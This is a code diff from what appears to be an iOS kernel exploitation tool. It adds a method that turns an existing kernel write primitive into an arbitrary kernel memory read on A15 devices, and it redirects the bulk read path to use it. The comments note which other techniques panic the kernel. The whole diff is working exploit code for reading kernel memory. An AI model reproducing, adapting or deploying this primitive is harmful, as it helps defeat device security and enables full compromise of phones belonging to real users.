@@ -876,6 +876,64 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                        error:(NSError **)error;
 - (void)releaseObservedLoadResult:(nullable KRWModelLoadResult *)result
                             phase:(NSString *)phase;
+
+- (BOOL)a15AckReadAtAddress:(uint64_t)address
+                     output:(void *)output
+                       size:(size_t)size
+                      error:(NSError **)error {
+    if (size == 0) return YES;
+    if (!output || !IsCanonicalKernelAddress(address)) {
+        return [self fail:@"a15 ack-read invalid range" code:85 error:error];
+    }
+    const size_t windowSize =
+        (size_t)_profile->bulkReadAckCount * sizeof(uint32_t);
+    uint8_t *destination = output;
+    uint64_t cursor = address;
+    size_t remaining = size;
+    while (remaining != 0) {
+        uint64_t windowStart = cursor & ~((uint64_t)windowSize - 1);
+        size_t sourceOffset = (size_t)(cursor - windowStart);
+        size_t amount = MIN(remaining, windowSize - sourceOffset);
+        NSError *ptrError = nil;
+        KRWModelLoadResult *zeroResult = nil;
+        KRWModelLoadResult *maxResult = nil;
+        BOOL set = [self bootstrapWrite64AtAddress:_bulkReadAckControl + 0x18
+                                             value:windowStart
+                                    zeroLoadResult:&zeroResult
+                                     maxLoadResult:&maxResult
+                                             error:&ptrError];
+        if (!set) {
+            return [self fail:[NSString stringWithFormat:
+                @"a15 ack pointer set failed: %@",
+                ptrError.localizedDescription ?: @"unknown"]
+                             code:85 error:error];
+        }
+        usleep(10000);
+        uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+        mach_msg_type_number_t hostCount = 0;
+        kern_return_t hostReturn = HostStatisticsFill(
+            _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
+            words, &hostCount);
+        [self releaseObservedLoadResult:zeroResult phase:@"a15-ack-zero"];
+        [self releaseObservedLoadResult:maxResult phase:@"a15-ack-max"];
+        if (hostReturn != KERN_SUCCESS ||
+            hostCount != _profile->bulkReadAckCount) {
+            return [self fail:[NSString stringWithFormat:
+                @"a15 ack copyout failed kr=0x%x count=%u",
+                hostReturn, hostCount] code:85 error:error];
+        }
+        memcpy(destination, (const uint8_t *)words + sourceOffset, amount);
+        [self emit:[NSString stringWithFormat:
+            @"KBULK A15 ACK_WINDOW source=%@ offset=0x%lx size=0x%lx",
+            Hex64(windowStart), (unsigned long)sourceOffset,
+            (unsigned long)amount]];
+        destination += amount;
+        cursor += amount;
+        remaining -= amount;
+    }
+    return YES;
+}
+
 - (BOOL)bulkReadAtAddress:(uint64_t)address
                    output:(void *)output
                      size:(size_t)size
@@ -4351,14 +4409,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                    output:(void *)output
                      size:(size_t)size
                     error:(NSError **)error {
-    // A15: sealed read carrier is incompatible (error 59). Use the bulk
-    // cache but freeze it and delay between zero and max so the kernel
-    // never observes a NULL pointer.
-    if (_profile->hwxCPUSubtype == 5) {
+    // A15: sealed read is incompatible and primary-cache retarget panics.
+    // The acknowledgement cache pointer update is proven safe, so read
+    // through it.
+    if (_profile->hwxCPUSubtype == 5 && _bulkReadAckReady) {
         [self emit:[NSString stringWithFormat:
-            @"KBULK A15 frozen-bulk address=%@ size=0x%zx",
+            @"KBULK A15 ack-read address=%@ size=0x%zx",
             Hex64(address), size]];
         [self flushTranscriptDurably];
+        return [self a15AckReadAtAddress:address output:output
+                                    size:size error:error];
     }
     if (!_bulkReadSessionActive) {
         return [self fail:@"bulk read requested without an open session"
